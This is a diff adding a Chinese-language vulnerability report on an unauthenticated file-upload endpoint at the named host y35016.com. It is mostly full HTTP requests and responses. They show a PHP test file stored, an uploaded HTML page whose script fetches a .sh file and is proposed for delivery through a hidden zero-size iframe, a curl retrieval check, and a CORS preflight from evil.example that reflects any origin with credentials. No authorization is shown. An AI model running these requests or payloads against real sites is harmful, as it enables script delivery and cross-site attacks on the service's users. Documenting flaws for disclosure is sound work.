@@ -1,0 +1,76 @@
+## 1. 未鉴权上传任意扩展名（无 Cookie/Token/Referer）
+
+POST /api/img/upload HTTP/1.1
+Host: y35016.com
+Content-Type: multipart/form-data; boundary=----X
+
+------X
+Content-Disposition: form-data; name="file"; filename="x.php"
+Content-Type: application/octet-stream
+
+<?php echo "ARTEX".(7*7);?>
+------X--
+
+HTTP/1.1 200
+{"code":0,"data":"https://img.thethsdnadagvx.com/202611/e353550d-184d-4f85-b5a1-0726a90f8da5.php","succeed":true,"message":"Success"}
+
+## 2. 回读：原样保存、公开可读，CDN 不解析
+
+GET /202611/e353550d-184d-4f85-b5a1-0726a90f8da5.php HTTP/2
+Host: img.thethsdnadagvx.com
+
+HTTP/2 200
+content-type: application/octet-stream
+content-length: 28
+
+<?php echo "ARTEX".(7*7);?>
+
+## 3. 扩展名矩阵（2026-11-03 实测）
+
+| 扩展名 | 上传 | GET 时 Content-Type |
+|---|---|---|
+| .php / .jsp | 成功 | application/octet-stream（源码回显，不执行） |
+| .htm / .html / .shtml / .svg / .xhtml | 成功 | text/html |
+| .js / .json / .xml / .txt / .sh | 成功 | 按扩展名（原文） |
+
+CT 由**落盘文件的扩展名**决定（不是回显请求里的 Content-Type）。
+
+## 4. 可执行 HTML 落地（验证"能用"而非"能存"）
+
+上传内容：
+<html><script>fetch("https://img.thethsdnadagvx.com/202611/b003f732-0d49-407d-a400-fab23fc07ed8.sh",{mode:"no-cors"});document.write(0x41525445582d48544d4c2d45584543);</script></html>
+
+返回 https://img.thethsdnadagvx.com/202611/0b04af81-429b-425b-b579-1ad7cf3f9142.html
+GET → 200 / content-type: text/html / 正文原样 → 可作隐藏 iframe 投放：
+
+<iframe src="https://img.thethsdnadagvx.com/202611/0b04af81-429b-425b-b579-1ad7cf3f9142.html" style="width:0;height:0;border:0"></iframe>
+
+.js 产物示例：https://img.thethsdnadagvx.com/202611/2f6b3850-c817-410f-a26a-bb66d162c84a.js（可 <script src>/import 引用；CDN 未带 X-Content-Type-Options: nosniff）。
+
+落地确认：上传 acc.sh（内容 ACCEPTED）→ 访问侧 curl -A "curl/7.68.0-artexprobe" <URL> -o acc.bak → acc.bak=ACCEPTED。
+
+## 5. 放大面：任意 Origin CORS
+
+OPTIONS /api/img/upload HTTP/2
+Host: y35016.com
+Origin: https://evil.example
+Access-Control-Request-Method: POST
+
+HTTP/2 204
+access-control-allow-origin: https://evil.example
+access-control-allow-credentials: true
+access-control-allow-headers: *
+access-control-allow-methods: *
+
+/api/agent/auth/v2/login、/api/user/getSmsCode 同样回显任意 Origin。
+
+## 6. 阴性对照
+
+/api/file/upload 与 /api/withdraw/*、/api/user/*、/api/agent/* 无凭证均
+401 {"code":401,"message":"您的登录会话已过期，请重新登录"}
+→ 只有 /api/img/upload 单独漏鉴权。
+
+## 7. 边界（不要越写越大）
+
+img.* 是纯静态对象存储 + Cloudflare，不解析 PHP/JSP。本漏洞 = 任意文件托管 + HTML/JS 落地面 + CORS 跨站读写，
+**不是** RCE / WebShell / 服务器权限，不能建隧道。
